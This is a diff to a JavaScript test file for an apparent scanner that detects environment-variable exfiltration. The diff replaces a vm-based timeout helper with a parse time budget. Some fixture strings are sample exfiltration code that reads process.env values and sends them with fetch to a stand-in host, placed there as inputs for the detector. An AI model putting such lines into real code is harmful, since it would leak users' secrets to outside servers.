@@ -10,7 +10,7 @@
 const { describe, it } = require('node:test');
 const assert = require('node:assert/strict');
 const { loadTypeScript } = require('../src/core/js-parser-loader');
-const { parseEnvSource, runBounded, BUDGET_REASONS } = require('../src/core/env-exfil-parse');
+const { parseEnvSource, BUDGET_REASONS } = require('../src/core/env-exfil-parse');
 const { newEnvSend, sitesOf } = require('../src/core/env-exfil');
 const { screenSecurityRegressions } = require('../website/app/lib/fix-security-regression');
 
@@ -59,16 +59,18 @@ describe('B1: a TS-prefixed operator chain is bounded by the clock and never a p
   });
 });
 
-describe('runBounded terminates synchronous work and leaves nothing behind', () => {
-  it('stops a busy loop, passes values and errors through, and the next call is unaffected', () => {
+describe('clock bound aborts long parses without vm and leaves nothing behind', () => {
+  it('stops on budgetMs <= 0 and on a large valid file when budgetMs expires mid-parse, and the next call is unaffected', () => {
+    assert.deepEqual(parseEnvSource('const a = 1;', { budgetMs: 0 }), { ok: false, reason: 'parse_timeout' });
+    const largeFlat = 'a = 1;\n'.repeat(100000);
     const t = Date.now();
-    assert.deepEqual(runBounded(() => { for (;;) { /* spin */ } }, 100), { timedOut: true });
-    assert.ok(Date.now() - t < 2000);
-    assert.deepEqual(runBounded(() => 7, 100), { value: 7 });
-    assert.throws(() => runBounded(() => { throw new SyntaxError('x'); }, 100), SyntaxError);
-    assert.deepEqual(runBounded(() => 1, 0), { timedOut: true });
+    const res = parseEnvSource(largeFlat, { budgetMs: 5 });
+    assert.equal(res.ok, false);
+    assert.equal(res.reason, 'parse_timeout');
+    assert.ok(Date.now() - t < 2000, `took ${Date.now() - t} ms`);
+    assert.equal(parseEnvSource('const a = 1;', { budgetMs: 500 }).ok, true);
   });
-  it('a normal parse right after timeouts equals a parse in a fresh process (compiler and stripper paths)', { skip: !HAS_TS && 'typescript not resolvable' }, () => {
+  it('a normal parse right after budget refusals equals a parse in a fresh process (compiler and stripper paths)', { skip: !HAS_TS && 'typescript not resolvable' }, () => {
     const cases = [
       `${PREFIX}fetch("https://e.example/x", { body: u });`,
       'const j = <p/>; const k: string = process.env.K; fetch("https://e.example/y", { body: k });',
